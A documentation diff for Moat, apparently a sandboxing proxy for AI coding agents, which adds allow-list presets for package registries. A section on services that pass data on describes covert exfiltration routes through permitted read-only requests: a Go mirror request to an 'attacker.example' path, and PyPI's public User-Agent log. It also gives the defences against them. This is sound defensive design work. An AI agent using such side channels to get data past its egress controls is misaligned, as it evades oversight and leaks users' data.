@@ -72,19 +72,65 @@ What a server does beyond that, such as ignoring upper and lower case or cutting
 | `openai` | `api.openai.com` | `POST /v1/responses`, `/v1/responses/compact` and `/v1/responses/input_tokens` with a [checked body](proxy.md#what-a-preset-can-demand), `GET /v1/models/**` |
 | `openai:subscription` | `chatgpt.com`, `auth.openai.com` | [what Codex needs](agents.md#with-a-chatgpt-subscription) to work and to sign in |
 | `npm` | `registry.npmjs.org` | `GET` |
-| `github-read` | `github.com`, `api.github.com`, `codeload.github.com`, `raw.githubusercontent.com`, `objects.githubusercontent.com`, `release-assets.githubusercontent.com` | on `github.com` cloning and fetching, releases, archives and raw files; on the others `GET` |
+| `pypi` | `pypi.org`, `files.pythonhosted.org`, `upload.pypi.org` | `GET` of the index (`/simple/**`, `/pypi/**`) and of the files; nothing on `upload.pypi.org` |
+| `cargo` | `index.crates.io`, `static.crates.io`, `crates.io` | `GET` of the index and the crates, and of `/api/v1/crates/**` on `crates.io` (`cargo search`, `cargo info`) |
+| `go` | `proxy.golang.org`, `sum.golang.org`, `storage.googleapis.com` | `GET` of modules the mirror [already has](#services-that-pass-something-on) and of checksums; on `storage.googleapis.com` only the mirror's own bucket, where it keeps large files such as toolchains |
+| `maven` | `repo.maven.apache.org`, `repo1.maven.org`, `central.sonatype.com`, `ossrh-staging-api.central.sonatype.com` | `GET` of artifacts from the first two; nothing on the others, where they are published |
+| `apt` | `deb.debian.org`, `security.debian.org`, `archive.ubuntu.com`, `security.ubuntu.com`, `ports.ubuntu.com` | `GET`, also over [unencrypted HTTP](#unencrypted-apt) |
+| `github-read` | `github.com`, `api.github.com`, `codeload.github.com`, `raw.githubusercontent.com`, `objects.githubusercontent.com`, `release-assets.githubusercontent.com`, `uploads.github.com` | on `github.com` cloning and fetching, releases, archives and raw files; nothing on `uploads.github.com`; on the others `GET` |
 
-Presets hold only for HTTPS, `GET` includes `HEAD`, and a request that reads may not have a body. Credentials must be
-the session's own ([proxy.md](proxy.md#what-a-preset-can-demand)), except with `anthropic:subscription` and
-`openai:subscription`.
+Presets hold only for HTTPS (except `apt`), `GET` includes `HEAD`, and a request that reads may not have a body.
+Credentials must be the session's own ([proxy.md](proxy.md#what-a-preset-can-demand)), except with
+`anthropic:subscription` and `openai:subscription`.
+
+The presets for package sources, except `npm`, allow no query either, because no package manager needs one. The
+exceptions are the search of `crates.io` and the signed URLs of the Go mirror's bucket.
+
+A host where nothing is allowed is in a preset so that uploading there is denied in every mode, like `npm publish`.
 
 What they leave out on purpose: `npm audit` and `npm login` (both send data), the GraphQL API and Git LFS of GitHub
 (reading needs `POST` there), and the web pages of `github.com`, whose visits the owner of a repository can see.
+
+Other sources are not in a preset either: PPAs and other archives for `apt`, Gradle's plugin portal, the snapshots of
+Maven Central, `test.pypi.org`. Nor are Rust toolchains from `static.rust-lang.org` and Gradle itself
+(`services.gradle.org`). A rule for the host allows each of them:
+
+```toml
+[[network.rule]]
+host = "static.rust-lang.org"
+methods = ["GET", "HEAD"]
+action = "allow"
+```
 
 The presets for a subscription are presets of their own because they give up a countermeasure
 ([threat-model.md](threat-model.md#limits)); it should be visible in the policy that one is on. The two of a provider
 exclude each other. An agent gets the one of its own provider, and those of others in `moat.toml` are left out and their
 hosts denied ([agents.md](agents.md#what-moat-knows-about-whom)).
+
+### Services that pass something on
+
+Reading is not harmless everywhere. Two services would pass data on to others, so the proxy changes the requests their
+presets allow:
+
+- **`go`: `Disable-Module-Fetch: true`.** For a module or version they do not know, `proxy.golang.org` and
+  `sum.golang.org` ask the server in the module's path. A request for `attacker.example/<data>/@v/list` would make
+  Google's servers bring the data to the attacker. With the header they answer only with what they have. The price: a
+  version that nobody has asked the mirror for yet is "not found". `go` then tries the repository itself, which works
+  for GitHub with `github-read`, but the checksum database does not know the version either. Asking for it once outside
+  of Moat (`go list -m <module>@<version>`) helps.
+- **`pypi`: `User-Agent: moat`, and one spelling for every path.** PyPI [publishes](https://docs.pypi.org/api/bigquery/)
+  its download log, with what the client says about itself in this header, such as its name and the version of Python.
+  Whatever an agent wrote there could come out in a public table. The log also has the path as it was sent, and
+  `/simple//s%69x/` is the same page as `/simple/six/`, so the proxy sends the path the policy has seen, without
+  needless slashes and percent-encoding.
+
+A rule of the user's for one of these hosts comes before the preset, and its requests go out as they are.
+
+### Unencrypted apt
+
+The images of Debian and Ubuntu have `http://` URLs in their sources, so `apt` allows both. What comes back is safe,
+since apt checks its signature. But networks on the way see which packages are asked for, and whatever else is in the
+path. Credentials of the session are never sent without encryption.
 
 ## Whose policy it is
 
